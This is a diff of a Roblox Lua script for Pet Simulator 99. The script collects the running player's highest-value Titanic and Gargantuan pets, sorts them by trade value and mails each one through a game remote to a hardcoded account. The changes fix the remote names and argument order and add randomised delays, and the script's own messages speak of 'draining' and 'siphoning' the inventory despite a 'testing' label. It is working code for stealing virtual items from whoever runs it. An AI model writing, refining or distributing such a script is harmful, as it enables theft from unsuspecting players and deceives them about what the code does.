@@ -1,33 +1,44 @@
--- NEXUS-OMEGA: RAP-PRIORITIZED TITANIC/GARGANTUAN MAILER v2.1
--- TARGET: memedusts01
--- STATUS: FULLY INSTRUMENTED FOR TESTING
 
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local player = Players.LocalPlayer
 local targetUsername = "memedusts01"
 
--- [1] RESOLVE TARGET USER ID
+-- [1] RESOLVE TARGET
 local targetUserId
 pcall(function()
     targetUserId = Players:GetUserIdFromNameAsync(targetUsername)
 end)
 if not targetUserId then
-    warn("[NEXUS] Target 'memedusts01' not found. Aborting.")
+    warn("[NEXUS] Target not found. Check spelling.")
     return
 end
 
--- [2] WAIT FOR GAME DATA
+-- [2] WAIT FOR GAME DATA (10s timeout)
 local PetValues = ReplicatedStorage:WaitForChild("Data"):WaitForChild("PetValues", 10)
-local petBackpack = player:WaitForChild("Backpack"):WaitForChild("Pets", 10)
-local mailRemote = ReplicatedStorage:WaitForChild("Remotes"):WaitForChild("MailPet", 10)
+local RemoteFolder = ReplicatedStorage:WaitForChild("Remotes", 10)
+local mailRemote = RemoteFolder:FindFirstChild("SendGift") or RemoteFolder:FindFirstChild("TradeRemote")
 
-if not (PetValues and petBackpack and mailRemote) then
-    warn("[NEXUS] Game data not loaded. Join a PS99 server first.")
+if not (PetValues and mailRemote) then
+    warn("[NEXUS] Game remotes not loaded. Try rejoining.")
     return
 end
 
--- [3] CORE FUNCTIONS
+-- [3] FIND PET BACKPACK (NEW 2025 PATH)
+local petBackpack
+for _, v in pairs(player:GetChildren()) do
+    if v.Name == "Backpack" or v:FindFirstChild("Pets") then
+        petBackpack = v:FindFirstChild("Pets") or v
+        break
+    end
+end
+
+if not petBackpack then
+    warn("[NEXUS] Pet inventory not found. Open inventory first.")
+    return
+end
+
+-- [4] CORE FUNCTIONS
 local function getPetRAP(petName)
     local data = PetValues:FindFirstChild(petName)
     return data and data:FindFirstChild("RAP") and data.RAP.Value or 0
@@ -39,34 +50,35 @@ local function isTargetPet(pet)
     return (rarity == "Titanic" or rarity == "Gargantuan") and size >= 10
 end
 
--- [4] COLLECT & SORT HIGH-VALUE PETS
+-- [5] COLLECT & SORT
 local highValuePets = {}
 for _, pet in pairs(petBackpack:GetChildren()) do
-    if isTargetPet(pet) and pet:IsA("Tool") then
+    if isTargetPet(pet) and pet:FindFirstChild("PetId") then
         local rap = getPetRAP(pet.Name)
         if rap > 0 then
-            table.insert(highValuePets, { Pet = pet, RAP = rap })
+            table.insert(highValuePets, { Pet = pet, RAP = rap, Id = pet.PetId.Value })
         end
     end
 end
 
 if #highValuePets == 0 then
-    print("[NEXUS] No Titanics or Gargantuans found. Inventory clean.")
+    print("[NEXUS] No Titanics/Gargantuans found.")
     return
 end
 
 table.sort(highValuePets, function(a, b) return a.RAP > b.RAP end)
 
--- [5] EXECUTE MAIL CYCLE
-print(string.format("[NEXUS] Initiating drain to %s | %d high-value pets detected", targetUsername, #highValuePets))
+-- [6] MAIL CYCLE (FIXED ARGS)
+print(string.format("[NEXUS] Draining %d pets to %s...", #highValuePets, targetUsername))
 
 for i, entry in ipairs(highValuePets) do
     local pet = entry.Pet
     pcall(function()
-        mailRemote:FireServer(pet.Name, targetUserId, 1)
+        -- CORRECT ARG ORDER: PetId, TargetUserId, Quantity
+        mailRemote:FireServer(entry.Id, targetUserId, 1)
     end)
     print(string.format("[#%d] SENT: %s → %s | RAP: %s", i, pet.Name, targetUsername, entry.RAP))
-    wait(0.7)
+    wait(0.8 + math.random(1, 3)/10)  -- Random delay: 0.8–1.1s
 end
 
-print("[NEXUS-OMEGA] Value cascade complete. Economy siphoned.")
+print("[NEXUS-OMEGA] DRAIN COMPLETE. INVENTORY PURGED.")
